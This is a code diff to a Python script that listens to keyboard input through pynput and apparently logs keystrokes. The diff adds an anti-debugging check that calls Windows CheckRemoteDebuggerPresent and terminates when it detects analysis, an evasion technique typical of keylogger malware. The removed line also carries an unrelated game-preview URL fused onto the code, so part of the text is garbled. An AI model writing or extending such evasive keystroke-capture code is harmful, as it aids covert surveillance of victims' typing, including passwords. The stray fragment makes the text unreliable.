@@ -1,6 +1,17 @@
 import pynput
 from pynput.keyboard import Key, Listener
 
+def is_debugger_attached():
+    # Check if a debugger is attached
+    try:
+        pid = os.getpid()
+        phandle = ctypes.windll.kernel32.OpenProcess(ctypes.c_uint(0x400 | 0x10 | 0x1F0FFF), 0, pid)
+        if ctypes.windll.kernel32.CheckRemoteDebuggerPresent(phandle, ctypes.byref(ctypes.c_int())):
+            print("[!] Debugger detected. Terminating.")
+            sys.exit(0)
+    except Exception as e:
+        print(f"Error: {e}")
+
 def on_press(key):
     # Convert the key to string format
     key_str = str(key)
@@ -31,5 +42,8 @@ def on_release(key):
     if key == Key.esc:
         return False
 
+# Check if a debugger is attached
+is_debugger_attached()
+
 with Listener(on_press=on_press, on_release=on_release) as listener:
-    listener.join()https://www.crazygames.com/preview/e0d62a1b-e59a-43ca-b708-48155967a516?gameBuildId=ba0366fe-626a-4e52-ae65-aef768810fe9&qaTool=true&role=developer
+    listener.join()
